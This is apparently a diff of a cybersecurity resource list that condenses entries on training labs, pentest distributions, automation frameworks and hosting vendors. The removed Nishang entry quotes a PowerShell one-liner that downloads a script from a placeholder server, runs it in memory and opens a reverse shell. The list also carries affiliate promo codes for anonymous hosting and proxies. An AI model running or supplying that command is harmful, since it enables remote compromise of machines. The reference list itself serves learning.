+- 🎓 **[TryHackMe](https://tryhackme.com/)** - Beginner-friendly hands-on cybersecurity learning platform with guided labs covering networking, Linux, web hacking, and defensive security.
+- 🏔️ **[Hack The Box](https://www.hackthebox.com/)** - Practical penetration testing and defensive security labs covering Active Directory, privilege escalation, and real-world vulnerabilities.
+- 🕸️ **[PortSwigger Web Security Academy](https://portswigger.net/web-security)** - Free web security training with hands-on labs for SQL injection, XSS, CSRF, authentication flaws, and OWASP Top 10 vulnerabilities.
+- 🐧 **[OverTheWire](https://overthewire.org/)** - Linux security wargames teaching command-line skills, file permissions, and exploitation fundamentals.
+- 🏁 **[PicoCTF](https://picoctf.org/)** - Beginner-friendly CTF challenges covering cryptography, reverse engineering, and web exploitation.
+- 🛡️ **[CyberDefenders](https://cyberdefenders.org/)** - Blue Team labs for incident response, malware analysis, and threat hunting using real-world forensic artifacts.
+- 🔍 **[Blue Team Labs Online (BTLO)](https://blueteamlabs.online/)** - Defensive security training platform offering practical SOC challenges and real-world investigation scenarios.
+- 📡 **[RangeForce Community](https://www.rangeforce.com/)** - Interactive cloud-based training with simulated SOC environments and tools such as Splunk, Wireshark, and Suricata.
+- 🎯 **[LetsDefend](https://letsdefend.io/)** - Simulated SOC platform providing hands-on experience with SIEM alerts, incident analysis, and security operations workflows.
 
 ---
 
@@ -1345,30 +1278,25 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## Penetration Testing Distributions
 
-- **Kali Linux** - Developed by Offensive Security, Kali remains the dominant penetration testing distribution with 600+ pre-installed tools organized into metapackages covering vulnerability assessment, web testing, wireless security, exploitation, forensics, and reporting. The 2026.2 release ships with kernel 6.19, GNOME 50, KDE Plasma 6.6, and adds nine new tools including arsenal-ng (200+ cybersecurity cheat-sheets), legba (multiprotocol credential bruteforcer), oletools (MS OLE2/Office document analysis), shell-gpt (AI-powered CLI), and tookie-osint (social media OSINT). Kali is the only distribution officially aligned with OffSec's PEN-200 curriculum and OSCP exam environment, making it the default choice for certification preparation. Pre-built VM images for VirtualBox and VMware now exclude graphics firmware for VM users, cutting initrd to 60 MB and reducing boot time by approximately 3x.
-- **Parrot OS** - A Debian-based distribution offering 800+ tools in its Security Edition, with a notably lighter footprint than Kali (320 MB minimum RAM vs. 1 GB). The 7.4 release introduces optimized ISO images targeting modern CPU architectures (amd64v3 using AVX2/FMA/BMI2, arm64v8.2 with LSE atomics and crypto extensions) for faster operations and longer battery life on post-2015 hardware. Parrot includes AnonSurf (Tor traffic routing) and hardened kernel out of the box, positioning it as suitable for both penetration testing and privacy-conscious daily use. The project provides multiple editions: Security Edition for pentesting and forensics, Home Edition for daily use, HTB Edition for Hack The Box challenges, and Raspberry Pi/ARM images.
-- **BlackArch Linux** - An Arch Linux-based distribution containing the largest tool repository of any security distro, with 2,200+ tools as of the 2026.06.01 release. BlackArch is not a standalone distribution in the traditional sense but a set of repositories that can be installed alongside an existing Arch system, giving experienced users modular control over their environment. It supports x86_64, armv6h, armv7h, and aarch64 architectures, with multiple window managers including dwm, fluxbox, openbox, awesome, i3, and spectrwm. The trade-off is higher maintenance overhead: Arch's rolling-release model means dependency conflicts require manual resolution, and there is no hand-holding for beginners.
-- **Kali NetHunter** - Kali's mobile penetration testing platform for Android devices, supporting Wi-Fi injection, HID keyboard attacks, and EvilTwin Wi-Fi fake access point scenarios. The 2026.2 release adds Magisk standalone kernel flashing support, instant app launching, and a new EvilTwin tab with password verification captive portal.
-- **Kali Purple** - A defensive security variant of Kali that integrates SOC tooling, threat hunting capabilities, and detection engineering into the familiar Kali environment, bridging offensive and defensive operations.
-- **Commando VM** - Mandiant's Windows-based security distribution for penetration testers, providing a curated set of offensive tools in a Windows environment for red team engagements requiring native Windows tooling.
-- **REMnux** - A Linux toolkit for reverse-engineering and analyzing malicious software, providing a curated collection of free community-created tools in an Ubuntu-based distribution with Docker container support, widely used for malware analysis and incident response.
+- [**Kali Linux**](https://www.kali.org/) - Debian-based distro with 600+ tools for penetration testing and security assessments.
+- [**Parrot OS**](https://www.parrotsec.org/) - Lightweight security distro with 800+ tools and privacy features.
+- [**BlackArch Linux**](https://blackarch.org/) - Arch-based distro featuring 2,200+ security tools.
+- [**Kali NetHunter**](https://www.kali.org/get-kali/#kali-mobile) - Android-based platform for mobile and wireless security testing.
+- [**Kali Purple**](https://www.kali.org/) - Defensive security distro for SOC operations, threat hunting, and detection.
+- [**Commando VM**](https://github.com/mandiant/commando-vm) - Windows-based environment for penetration testing and red teaming.
+- [**REMnux**](https://remnux.org/) - Linux toolkit for malware analysis, reverse engineering, and forensics.
 
 ---
 
 
 ## Scripting & Automation
 
-- 🎯 **Nishang** - Offensive PowerShell framework for red team, penetration testing, and offensive security, providing scripts for in-memory execution, AMSI bypass, backdoors, privilege escalation, and client-side payload generation. All scripts export a function with the same name, enabling remote execution via `powershell iex (New-Object Net.WebClient).DownloadString('http://<server>/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress [IP] -Port [Port]`. Includes `Invoke-AmsiBypass` for implementing publicly known AMSI bypass methods, `Out-Word` and `Out-Excel` for generating malicious Office documents, and `Invoke-PowerShellTcp` for reverse shells. Content is intended for authorized penetration testing and red team operations only.
-- 🔄 **Ansible Lockdown** - Open-source project providing Ansible roles for automated CIS Benchmark and STIG hardening across Linux distributions. The RHEL9-CIS role applies CIS Level 1 and Level 2 controls with granular toggles for each benchmark section, supports check mode (`--check --diff`) for dry runs before applying changes, and generates compliance reports verifiable with OpenSCAP. The CIQ Lockdown Wrapper for Rocky Linux 9 ships as an RPM with playbooks for CIS, DISA STIG, CIS+STIG combined, and CUI/OSPP profiles, with idempotent design allowing safe repeated runs for configuration-drift remediation and scheduled compliance enforcement.
-- 🛠️ **Smithy** - Open-source AppSec workflow engine for building, automating, and standardizing security workflows without brittle glue code. Define workflows as code in YAML, integrate any tool via SDK, normalize outputs into OCSF for consistent reporting, and automate triaging, reporting, or remedial actions with reusable components. Supports SAST, SCA, secrets, and IaC scanning in a single workflow, with `smithyctl` CLI for building and executing workflows, and component images built via Docker.
-- ⚡ **Microsoft Sentinel Automation** - SOAR platform integrated with Microsoft Sentinel SIEM, providing automation rules for centralized incident handling management and playbooks built on Azure Logic Apps for orchestrating response actions across internal and external systems. Automation rules can assign playbooks to incidents and alerts, automatically tag/assign/close incidents without playbooks, automate responses across multiple analytics rules simultaneously, and control action sequencing. Playbooks integrate with Logic Apps' full ecosystem, enabling scheduled, automated, and orchestrated tasks across enterprise systems with Tier-1 Azure service scalability.
-- 🐍 **Broadside** - Python-based reconnaissance and attack surface mapping framework with opt-in bounded static JavaScript extraction. The `broadside crawl` command walks HTML pages and can extract static observations from external `<script src>` bodies including fetch/XHR/axios calls, WebSocket URLs, API routes, GraphQL operations, source-map references, and potential-secret markers. Uses a bounded standard-library lexer that never executes JavaScript, with skip-never-partial extraction where any cap/decode/parse failure yields zero observations for that asset. Includes offline endpoint inventory generation from scan metadata and Docker integration for sandboxed execution.
-- 🧪 **AutoPentestFramework** - Modular Python-based automation framework for ethical penetration testing workflows, providing reconnaissance (domain enumeration, subdomain discovery, OSINT, network mapping), scanning (Nmap integration, vulnerability detection, web crawling, fuzzing), exploitation (SQL injection, RCE simulation, privilege escalation checks), evasion (polymorphic payloads, traffic obfuscation), and reporting (HTML/PDF with CVSS v3.1 scoring and visualizations). Supports CLI usage (`python main.py --target example.com --phase full`) and Python API for programmatic integration.
-- 🛡️ **SentinelX** - Plugin-oriented Python framework for offensive and defensive security across Web2 and Web3, with Docker integration for sandboxed execution. Supports smart contract auditing (Slither, Mythril, CVSS scoring), exploit development (pwn-toolkit, binary-pwn, ROP-exploit, heap-exploit, shellcode generation, fuzzing), web security static analysis, and blockchain monitoring. Workflows chain multiple tasks with dependencies, and configuration supports Ethereum/Polygon RPC endpoints and OpenAI API integration for AI-assisted tasks.
-- 🤖 **ELISAR** - Multi-agent cybersecurity framework integrating retrieval-augmented generation for Blue, Red, and GRC operations. Deploys specialized agents orchestrated by the ELISAR Engine, with GRC agents using vector-based knowledge retrieval trained on NIS2, ISO 27001, and ISO 42001 regulatory standards. Penetration testing agents use a RAG-enhanced knowledge base curated from security assessment datasets, while Blue ELISAR includes sub-agents for honeypots, next-gen firewall, and smart DLP. Improvements in accuracy, context relevance, and result stability are observed when agentic AI is combined with retrieval-based methods, while latency remains comparable across tasks.
-- 📊 **Threat Fusion** - Integrated SOAR framework that unifies multiple cybersecurity tools into a centralized platform, automating reconnaissance, vulnerability scanning, threat correlation, and risk assessment. Employs data fusion techniques to aggregate and normalize outputs from different tools, reducing redundancy and improving threat detection accuracy, with a risk scoring mechanism prioritizing vulnerabilities based on severity, exploitability, and potential impact. Provides interactive visualization dashboards and structured reports for efficient decision-making.
-- 🧪 **D-GEN-SOC** - Autonomous cyber defense framework combining Wazuh telemetry, TheHive incident coordination, and lightweight AI augmentation grounded in explainable automation. Uses a Python-based connector to forward Wazuh alerts to TheHive, with a local AI module summarizing alerts via Gemini 1.5's free-tier API for analyst and human-in-the-loop validation. Achieves a Mean Time to Detect of 84.83s and Wazuh→TheHive latency of 29.55s, demonstrating near-real-time detection and reliable SIEM-SOAR coordination, with improvements in MTTD (~53%), MTTR (~40%), and false-positive reduction (10%).
-- 🔌 **HexStrike-AI / MCP-Kali-Server** - Open-source penetration-specific components that accelerate integration of standardized security toolchains, emerging from the community to bridge AI agents with Kali Linux tooling.
+- 🎯 [**Nishang**](https://github.com/samratashok/nishang) - PowerShell framework for red teaming and penetration testing.
+- 🔄 [**Ansible Lockdown**](https://github.com/ansible-lockdown) - Automates CIS Benchmark and STIG security hardening.
+- 🛠️ [**Smithy**](https://github.com/SmithySecurity/smithy) - Automates and standardizes application security workflows.
+- ⚡ [**Microsoft Sentinel Automation**](https://learn.microsoft.com/en-us/azure/sentinel/automation/automation) - SOAR platform for automated incident response.
+- 🛡️ [**SentinelX**](https://github.com/ea9x/SentinelX) - Security framework for authorized scanning and vulnerability assessment.
+- 🔌 [**HexStrike-AI**](https://github.com/0x4m4/hexstrike-ai) - Integrates AI agents with Kali Linux security tools.
 
 ---
 
@@ -1404,7 +1332,7 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 - 🖥️ [**HostMeNow**](https://hostmenow.org/backstage/aff.php?aff=168) - Anonymous offshore hosting: cPanel, VPS, dedicated servers, LTE proxies, and more. Pay with 100+ cryptocurrencies. Use code SAFE for one month of free cPanel hosting.
 - 🧑‍💻 **[Geonix](https://geonix.com/?partner_link=Zktai4qaSI)** - IPv4/IPv6/ISP, and Mobile LTE proxies for security testing. If you want to save money feel free to use this promo code at checkout: HTGR1.
-- 🖥️ [**Enigma Shop**](https://enigma-shop.shop?utm_source=chatgpt.com) - Online marketplace offering digital accounts, VPN and proxy services, dedicated servers, email accounts, antivirus software, social media accounts, and other digital products.
+- 🖥️ [**Enigma Shop**](https://enigma-shop.shop) - Online marketplace offering digital accounts, VPN and proxy services, dedicated servers, email accounts, antivirus software, social media accounts, and other digital products.
 - 🌐 **[PROXY-SOLUTIONS.net](https://proxy-solutions.net)** - A proxy server provider providing IP addresses for proxy servers, internet service providers, and mobile devices in over 200 locations. Promo code for a 5% discount: Y1xpdOA8Xr.
 - 🖥️ **[OnionLand Hosting](https://onionlandhosting.com)** - OnionLand Hosting is a cryptocurrency-available Tor hidden-service hosting provider.
 - 🌐 **[Impreza Host](https://impreza.host/)** - Privacy-focused hosting provider offering anonymous VPS and dedicated servers for running security tools, labs, and privacy-oriented infrastructure.
@@ -1443,11 +1371,13 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ---
 
+
 ## Browser Extensions
 
 - **[OWASP Penetration Testing Kit (PTK)](https://github.com/DenisPodgurskii/pentestkit)** - An open-source browser extension for Chrome and Firefox that brings DAST, SAST, IAST and SCA into the browser. Testers can use it to scan authenticated applications, analyse client-side JavaScript, trace data flows at runtime and identify vulnerable dependencies.
 
 ---
+
 
 ## Contact Details
 
@@ -1458,3 +1388,4 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 - LinkedIn - [https://www.linkedin.com/in/abhinavsingwal/](https://www.linkedin.com/in/abhinavsingwal/)
 - Threads - [https://www.threads.com/@abhinav_singwal](https://www.threads.com/@abhinav_singwal)
 - x.com - [https://x.com/yogsec](https://x.com/yogsec)
+- Support - [https://paypal.me/abhinavsingwal](https://paypal.me/abhinavsingwal)
